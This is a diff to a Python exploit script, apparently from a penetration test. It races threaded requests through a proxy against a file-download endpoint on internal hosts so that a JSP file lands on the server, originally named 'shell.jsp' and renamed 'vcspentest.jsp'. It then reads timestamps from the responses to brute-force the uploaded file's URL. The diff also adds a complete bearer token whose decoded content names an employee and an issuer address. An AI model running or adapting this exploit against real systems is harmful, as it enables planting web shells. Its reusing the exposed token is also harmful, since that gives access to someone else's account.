@@ -50,7 +50,7 @@ import socket, threading, re, time
 PROXY = ("10.255.249.230", 8888)
 TARGET_HOST = "10.30.132.82"
 TARGET_PORT = 8081
-TOKEN = "eyJhbGci...nTwhxQ0sXLgKFDTG0bOJWHQ"
+TOKEN = "eyJhbGciOiJFUzI1NiJ9.eyJzdWIiOiIxODEwOTQiLCJlbXBsb3llZUlkIjo0NzA1NDQsImVtcGxveWVlQ29kZSI6IjE4MTA5NCIsInVzZXJuYW1lIjoiMTgxMDk0IiwiaXN2aXAiOjEsInNzaWQiOiI0ZDc4NGYzNC0xMTE0LTQyNDQtODUxOS02ZGNhYTY5MzlhZWYiLCJkZXZpY2VMb2NhbFNlbmQiOiJNb3ppbGxhLzUuMCAoV2luZG93cyBOVCAxMC4wOyBXaW42NDsgeDY0OyBydjoxNTkuMCkgR2Vja28vMjAxMDAxMDEgRmlyZWZveC8xNTkuMEFORCIsImlhdCI6MTc5ODUxMDI2NiwiZXhwIjoxNzk4NTk2NjY2LCJpc3MiOiJ0dWFuZG41QHZpZXR0ZWwuY29tLnZuIn0.NytXGmoDskOjqYw4Xt_Xl4zl6-sabJxm22UVQ5i7AKy0j_WVdMoY9E2R2eJv9v-nTwhxQOsXLgKFDTGOb0JWHQ"
 FILEPATH = "470544/1798527414820_ef8b7995-aa79-40f2-895d-36fb77b59cff.jsp"
 
 def connect_via_proxy():
@@ -77,9 +77,9 @@ def recv_all(s):
     return data.decode(errors='ignore')
 
 def make_request(filename):
-    body = 'data={"fileName":"' + filename + '","filePath":"' + FILEPATH + '","storage":"storage_4_tmp","type":"5"}&isSecurity=0'
+    body = 'data={"fileName":"' + filename + '","filePath":"' + FILEPATH + '","storage":"storage_4_tmp","type":"5"}'
     req = (
-        f"POST /ServiceMobile_V02/resources/file/downloadTmpFile HTTP/1.1\r\n"
+        f"POST /ServiceMobile_V02/resources/Files/downloadTmpFile HTTP/1.1\r\n"
         f"Host: {TARGET_HOST}:{TARGET_PORT}\r\n"
         f"Authorization: Bearer {TOKEN}\r\n"
         f"Content-Type: application/x-www-form-urlencoded\r\n"
@@ -95,7 +95,7 @@ barrier = threading.Barrier(3)
 
 def send_probe(name, order):
     s = connect_via_proxy()
-    req = make_request("/shell.jsp")
+    req = make_request("/vcspentest.jsp")
     barrier.wait()
     if order == 3:
         time.sleep(0.002)
@@ -103,13 +103,12 @@ def send_probe(name, order):
     resp = recv_all(s)
     s.close()
     results[name] = resp
-    # In ngay khi nhận được
     print(f"\n=== {name} ({len(resp)} bytes) ===")
-    print(resp[-600:])  # in 600 ký tự cuối (chứa body)
+    print(resp[-600:])
 
 def send_drop(name):
     s = connect_via_proxy()
-    req = make_request("shell.jsp")
+    req = make_request("vcspentest.jsp")
     barrier.wait()
     time.sleep(0.001)
     s.send(req)
@@ -124,24 +123,18 @@ t3 = threading.Thread(target=send_probe, args=("after", 3))
 t1.start(); t2.start(); t3.start()
 t1.join();  t2.join();  t3.join()
 
-# Parse timestamps
 all_resp = results.get("before","") + results.get("after","")
 timestamps = re.findall(r'ServiceMobile_V02/(\d{13})', all_resp)
 if timestamps:
     ts = [int(t) for t in timestamps]
     t_min, t_max = min(ts), max(ts)
     print(f"\n{'='*50}")
-    print(f"[*] T_before = {ts[0] if len(ts)>0 else '?'}")
+    print(f"[*] T_before = {ts[0]}")
     print(f"[*] T_after  = {ts[-1] if len(ts)>1 else '?'}")
     print(f"[*] Range: {t_max - t_min} ms")
-    print(f"[*] Brute: GET /ServiceMobile_V02/{{T}}shell.jsp")
+    print(f"[*] Brute: GET /ServiceMobile_V02/{{T}}vcspentest.jsp")
     print(f"    T = {t_min}..{t_max}")
 else:
     print("\n[!] Không tìm thấy timestamp!")
-    print("[!] Check response body:")
     for name in ["before", "after"]:
-        r = results.get(name, "")
-        if "FileNotFoundException" in r or "timestamp" in r:
-            print(f"  [{name}] có error info")
-        else:
-            print(f"  [{name}] length={len(r)}, last 200: {r[-200:]}")
+        print(f"  [{name}] last 300: {results.get(name,'')[-300:]}")
